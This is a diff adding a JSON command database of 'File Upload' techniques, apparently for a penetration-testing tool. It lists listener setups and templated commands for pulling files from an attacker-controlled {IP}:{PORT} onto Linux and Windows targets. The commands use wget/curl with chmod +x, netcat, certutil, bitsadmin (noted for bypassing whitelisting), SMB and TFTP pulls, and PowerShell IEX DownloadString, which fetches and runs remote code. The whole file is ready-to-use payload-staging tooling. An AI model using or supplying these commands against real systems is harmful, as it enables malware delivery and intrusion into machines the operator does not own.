@@ -1,0 +1,166 @@
+{
+  "category": "File Upload",
+  "entries": [
+    {
+      "id": "wget",
+      "binaries": ["wget"],
+      "platform": ["linux"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Download file from attacker HTTP server",
+      "commands": [
+        "wget http://{IP}:{PORT}/{FILE} -O /tmp/{FILE}",
+        "wget -q http://{IP}:{PORT}/{FILE} -O /tmp/{FILE} && chmod +x /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "curl",
+      "binaries": ["curl"],
+      "platform": ["linux", "windows"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Download file from attacker HTTP server",
+      "commands": [
+        "curl http://{IP}:{PORT}/{FILE} -o /tmp/{FILE}",
+        "curl -s http://{IP}:{PORT}/{FILE} -o /tmp/{FILE} && chmod +x /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "nc-transfer",
+      "binaries": ["nc", "ncat"],
+      "platform": ["linux"],
+      "attacker": "nc -lvnp {PORT} < {FILE}",
+      "description": "Netcat file pull",
+      "commands": [
+        "nc {IP} {PORT} > {FILE}"
+      ]
+    },
+    {
+      "id": "python-upload",
+      "binaries": ["python", "python3"],
+      "platform": ["linux"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Pull file via python urllib",
+      "commands": [
+        "python3 -c 'import urllib.request; urllib.request.urlretrieve(\"http://{IP}:{PORT}/{FILE}\", \"/tmp/{FILE}\")'"
+      ]
+    },
+    {
+      "id": "python-ftp",
+      "binaries": ["python", "python3"],
+      "platform": ["linux"],
+      "attacker": "python3 -m pyftpdlib -p {PORT} -w",
+      "description": "Pull file via FTP",
+      "commands": [
+        "python3 -c 'import ftplib; f=ftplib.FTP(); f.connect(\"{IP}\",{PORT}); f.retrbinary(\"RETR {FILE}\", open(\"/tmp/{FILE}\",\"wb\").write)'"
+      ]
+    },
+    {
+      "id": "scp",
+      "binaries": ["scp"],
+      "platform": ["linux"],
+      "description": "Copy file over SSH, needs key or password for user@{IP}",
+      "commands": [
+        "scp user@{IP}:/opt/{FILE} /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "rsync",
+      "binaries": ["rsync"],
+      "platform": ["linux"],
+      "description": "Rsync pull from attacker rsync daemon",
+      "commands": [
+        "rsync -avz rsync://{IP}/share/{FILE} /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "openssl-fetch",
+      "binaries": ["openssl"],
+      "platform": ["linux"],
+      "attacker": "openssl s_server -quiet -key key.pem -cert cert.pem -port {PORT} < {FILE}",
+      "description": "Encrypted file pull over TLS",
+      "commands": [
+        "openssl s_client -quiet -connect {IP}:{PORT} > /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "certutil",
+      "binaries": ["certutil"],
+      "platform": ["windows"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Windows file download via certutil",
+      "commands": [
+        "certutil -urlcache -f http://{IP}:{PORT}/{FILE} C:\\\\Temp\\\\{FILE}"
+      ]
+    },
+    {
+      "id": "powershell-download",
+      "binaries": ["powershell", "pwsh"],
+      "platform": ["windows"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Windows download via PowerShell",
+      "commands": [
+        "powershell -c \"IEX(New-Object Net.WebClient).DownloadFile('http://{IP}:{PORT}/{FILE}','C:\\\\Temp\\\\{FILE}')\"",
+        "powershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://{IP}:{PORT}/{FILE}')\"",
+        "powershell -c \"Invoke-WebRequest -Uri 'http://{IP}:{PORT}/{FILE}' -OutFile 'C:\\\\Temp\\\\{FILE}'\""
+      ]
+    },
+    {
+      "id": "bitsadmin",
+      "binaries": ["bitsadmin"],
+      "platform": ["windows"],
+      "attacker": "python3 -m http.server {PORT}",
+      "description": "Windows download via BITS, often allowed by app whitelisting",
+      "commands": [
+        "bitsadmin /transfer job /download /priority high http://{IP}:{PORT}/{FILE} C:\\\\Temp\\\\{FILE}"
+      ]
+    },
+    {
+      "id": "smb-pull",
+      "binaries": ["cmd", "powershell"],
+      "platform": ["windows"],
+      "attacker": "smbserver.py share . -smb2support",
+      "description": "Windows pull from attacker SMB share",
+      "commands": [
+        "copy \\\\{IP}\\\\share\\\\{FILE} C:\\\\Temp\\\\{FILE}",
+        "net use \\\\{IP}\\\\share && copy \\\\{IP}\\\\share\\\\{FILE} C:\\\\Temp\\\\{FILE}"
+      ]
+    },
+    {
+      "id": "tftp",
+      "binaries": ["tftp"],
+      "platform": ["windows"],
+      "attacker": "atftpd --daemon --port 69 .",
+      "description": "Older Windows targets, TFTP pull, no auth, UDP 69",
+      "commands": [
+        "tftp -i {IP} GET {FILE} C:\\\\Temp\\\\{FILE}"
+      ]
+    },
+    {
+      "id": "base64-paste",
+      "binaries": ["base64"],
+      "platform": ["linux"],
+      "description": "No network, paste a base64 blob into the terminal and decode",
+      "commands": [
+        "echo 'BASE64_BLOB' | base64 -d > /tmp/{FILE} && chmod +x /tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "certutil-decode",
+      "binaries": ["certutil"],
+      "platform": ["windows"],
+      "description": "No network on Windows, paste base64 then decode",
+      "commands": [
+        "certutil -decode in.txt C:\\\\Temp\\\\{FILE}"
+      ]
+    },
+    {
+      "id": "ftp",
+      "binaries": ["ftp"],
+      "platform": ["linux"],
+      "attacker": "python3 -m pyftpdlib -p {PORT} -w",
+      "description": "Classic FTP pull, heredoc so it runs unattended",
+      "commands": [
+        "ftp {IP} << EOF\\nbin\\nget {FILE}\\nquit\\nEOF"
+      ]
+    }
+  ]
+}
